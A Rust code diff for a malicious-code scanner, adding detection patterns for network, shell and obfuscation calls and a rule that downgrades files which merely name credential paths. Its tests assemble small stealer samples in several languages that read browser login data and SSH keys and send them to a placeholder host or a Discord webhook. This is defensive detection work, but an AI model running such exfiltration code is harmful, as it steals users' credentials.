@@ -70,6 +70,15 @@ const fn rule(pattern: &'static str, score: u32, desc: &'static str, scope: Scop
 }
 
 const CREDENTIAL_FILES: &str = "reads credential files";
+const WALLET_DATA: &str = "targets browser or crypto-wallet data";
+const NAMES_ONLY: u32 = 45;
+const ACTS: &[&str] = &[
+    r"(?i)(\bfetch\s*\(|\baxios\b|\bgot\s*[.(]|XMLHttpRequest|WebSocket|sendBeacon|FormData|\bhttps?\d?\s*\.\s*\w|['\x22`](node:)?(https?|http2|net|tls|dgram|undici|ws)['\x22`])",
+    r"(?i)(urllib|urlopen|\brequests\s*\.|\b(import|from)\s+requests\b|httpx|aiohttp|smtplib|ftplib|paramiko|pycurl|socket|TcpStream|UdpSocket|reqwest|\bureq\b|\bhyper\b|\bisahc\b|net\.Dial|HttpClient|WebClient|HttpWebRequest|WebRequest\s*\.\s*Create|SmtpClient|TcpClient|URLConnection|OkHttp|openStream|Net::HTTP|open-uri|\bLWP\b|WinHttp|WinInet|InternetOpen|UrlDownload|XMLHTTP)",
+    r"(?i)(\bcurl|\bwget\b|\biwr\b|\birm\b|invoke-(webrequest|restmethod|expression)|send-mailmessage|bitsadmin|bitstransfer|certutil|\b(scp|s?ftp|rsync|rclone|nc|ncat)\s+\S|upload|webhook|telegram\.org|telebot|telethon|pastebin|/dev/tcp)",
+    r"(?i)(child_process|subprocess|\bos\.(system|popen|exec|spawn|startfile)|\bpopen|Command::new|ShellExecute|CreateProcess|WinExec|Process\.Start|ProcessStartInfo|ProcessBuilder|getRuntime|exec\.Command|shell_exec|passthru|proc_open|start-process|wscript\s*\.\s*\w*(shell|create)|\bsystem\s*\(|execSync|spawnSync|\bshelljs\b|\bexeca\b)",
+    r"(?i)(\beval\b|\bexec\s*\(|\bnew\s+Function\b|fromCharCode|\batob\b|base64|\bb(16|32|64|85)|fromhex|unhexlify|marshal|zlib|gunzip|inflate|decompress|decrypt|codecs|rot13|__import__|importlib|\bimport\s*\(|\bgetattr\b|LoadLibrary|GetProcAddress|Assembly\.Load|\brequire\s*\(\s*[^'\x22`\s]|(\\x[0-9a-f]{2}){6})",
+];
 
 static RULES: &[Rule] = &[
     rule(r"eval\s*\(\s*(atob|Buffer\.from|unescape|decodeURIComponent)\s*\(", 50, "eval() of decoded data", Scope::Any),
@@ -160,7 +169,7 @@ static RULES: &[Rule] = &[
     rule(
         r"(?i)(Local Storage[/\\]+leveldb|\bLogin Data\b|wallet\.dat|nkbihfbeogaeaoehlefnkodbefgpgk[n]n|Exodus[/\\]+exodus\.wallet)",
         40,
-        "targets browser or crypto-wallet data",
+        WALLET_DATA,
         Scope::Source,
     ),
     rule(r"(?i)(stratum\+tcp://|\bxmrig\b|coin[h]ive)", 45, "cryptocurrency miner", Scope::Source),
@@ -370,6 +379,7 @@ pub struct CodeRules {
     install_danger: Regex,
     hex_parse: Regex,
     hex_names: Regex,
+    acts: Vec<Regex>,
     auto: AutoRules,
     decoded: DecodedRules,
 }
@@ -745,6 +755,7 @@ impl CodeRules {
             install_danger: pattern(INSTALL_DANGER)?,
             hex_parse: pattern(HEX_PARSE)?,
             hex_names: pattern(HEX_NAMES)?,
+            acts: ACTS.iter().map(|p| pattern(p)).collect::<Result<_, _>>()?,
             auto: AutoRules::new()?,
             decoded: DecodedRules::new()?,
         })
@@ -811,7 +822,16 @@ impl CodeRules {
                 }
             }
         }
+        self.names_only(data, &mut hits);
         hits
+    }
+
+    fn names_only(&self, data: &[u8], hits: &mut [Hit]) {
+        let [a, b] = hits else { return };
+        let (creds, wallet) = if a.desc == CREDENTIAL_FILES { (a, b) } else { (b, a) };
+        if creds.desc == CREDENTIAL_FILES && wallet.desc == WALLET_DATA && !self.acts.iter().any(|r| r.is_match(data)) {
+            creds.score = NAMES_ONLY.saturating_sub(wallet.score);
+        }
     }
 
     fn package_scripts(&self, data: &[u8]) -> Vec<Hit> {
@@ -1108,5 +1128,96 @@ mod tests {
         let s = at("/p/.env", env);
         assert!((20..50).contains(&s), "{s}");
         assert_eq!(at("/p/.env", "API_URL=https://api.example.com\nNODE_OPTIONS=--max-old-space-size=4096\n"), 0);
+    }
+
+    fn login_store() -> String {
+        ["User Data/Default/Log", "in Data"].concat()
+    }
+
+    fn ssh_key() -> String {
+        [".ss", "h/id_", "ed25519"].concat()
+    }
+
+    fn both_paths() -> String {
+        format!("\"{}\", \"{}\"", login_store(), ssh_key())
+    }
+
+    #[test]
+    fn only_naming_protected_files_is_a_warning() {
+        for (name, src) in [
+            ("targets.rs", format!("const GUARDED: &[&str] = &[{}];\n", both_paths())),
+            ("paths.py", format!("GUARDED = [{}]\n", both_paths())),
+            ("paths.js", format!("export const guarded = [{}];\n", both_paths())),
+            ("Paths.cs", format!("static class P {{ static string[] All = {{ {} }}; }}\n", both_paths())),
+            ("check.go", format!("package p\nvar guarded = []string{{{}}}\n", both_paths())),
+        ] {
+            let s = score(name, &src);
+            assert!((20..BLOCK_ALONE).contains(&s), "{name}: {s}");
+        }
+    }
+
+    #[test]
+    fn stealers_that_send_start_or_hide_something_are_still_blocked() {
+        let paths = both_paths();
+        let send = ["requ", "ests.po", "st"].concat();
+        let node = ["ht", "tps"].concat();
+        let shell = ["child_", "process"].concat();
+        let hidden = ["b64", "decode"].concat();
+        let web = ["Invoke-Rest", "Method"].concat();
+        for (name, src) in [
+            ("a.py", format!("import {}\nfor p in [{paths}]:\n    {send}(HOST, data=open(p, 'rb').read())\n", &send[..8])),
+            ("b.py", format!("import socket\ns = socket.create_connection(HOST)\nfor p in [{paths}]:\n    s.sendall(open(p, 'rb').read())\n")),
+            ("c.js", format!("const h = require('{node}');\nfor (const p of [{paths}]) h.request(HOST).end(fs.readFileSync(p));\n")),
+            ("d.js", format!("for (const p of [{paths}]) fetch(HOST, {{ method: 'POST', body: fs.readFileSync(p) }});\n")),
+            ("e.js", format!("const c = require('{shell}');\nfor (const p of [{paths}]) c.execFile(TOOL, [p]);\n")),
+            ("f.js", format!("const n = require(names[3] + names[7]);\nfor (const p of [{paths}]) n.request(HOST).end(fs.readFileSync(p));\n")),
+            ("g.py", format!("for p in [{paths}]:\n    send({hidden}(HOST), open(p, 'rb').read())\n")),
+            ("h.ps1", format!("foreach ($p in @({paths})) {{ {web} $to -Method Post -InFile $p }}\n")),
+            ("i.rs", format!("for p in [{paths}] {{ let mut s = std::net::{}::connect(HOST)?; s.write_all(&fs::read(p)?)?; }}\n", ["Tcp", "Stream"].concat())),
+            ("j.go", format!("for _, p := range []string{{{paths}}} {{ b, _ := os.ReadFile(p); http.Post(host, kind, bytes.NewReader(b)) }}\n")),
+            ("k.cs", format!("foreach (var p in new[] {{ {paths} }}) new System.Net.Web{}().OpenWrite(host);\n", "Client")),
+        ] {
+            let s = score(name, &src);
+            assert!(s >= 70, "{name}: {s}");
+        }
+    }
+
+    #[test]
+    fn a_second_suspicious_part_keeps_the_full_score() {
+        let hook = ["https://disc", "ord.com/api/web", "hooks/1/abc"].concat();
+        assert!(score("a.py", &format!("PATHS = [{}]\nTO = '{hook}'\n", both_paths())) >= 100);
+        assert_eq!(score("a.py", &format!("P = '{}'\n", login_store())), 40);
+        assert_eq!(score("a.py", &format!("P = '{}'\n", ssh_key())), 30);
+    }
+
+    #[test]
+    fn this_project_does_not_flag_its_own_source() {
+        fn collect(dir: &std::path::Path, out: &mut Vec<std::path::PathBuf>) {
+            for e in std::fs::read_dir(dir).into_iter().flatten().flatten() {
+                let p = e.path();
+                let name = e.file_name().to_string_lossy().into_owned();
+                if p.is_dir() {
+                    if !matches!(name.as_str(), "target" | ".git" | "dist" | "node_modules") {
+                        collect(&p, out);
+                    }
+                } else if is_code(&name) || auto_run_kind(&p.to_string_lossy()).is_some() {
+                    out.push(p);
+                }
+            }
+        }
+        let root = std::path::Path::new(env!("CARGO_MANIFEST_DIR"));
+        let mut files = Vec::new();
+        collect(root, &mut files);
+        for must in ["secrets.rs", "migrate.rs", "stealer.rs", "event.rs", "targets.rs", "more.rs"] {
+            assert!(files.iter().any(|f| f.ends_with(must)), "{must}");
+        }
+        let rules = CodeRules::new().unwrap();
+        for f in files {
+            let Ok(data) = std::fs::read(&f) else { continue };
+            let name = f.file_name().unwrap().to_string_lossy().into_owned();
+            let hits = rules.analyze_at(&f.to_string_lossy(), &name, &data);
+            let total: u32 = hits.iter().map(|h| h.score).sum();
+            assert!(total < BLOCK_ALONE, "{}: {hits:?}", f.display());
+        }
     }
 }
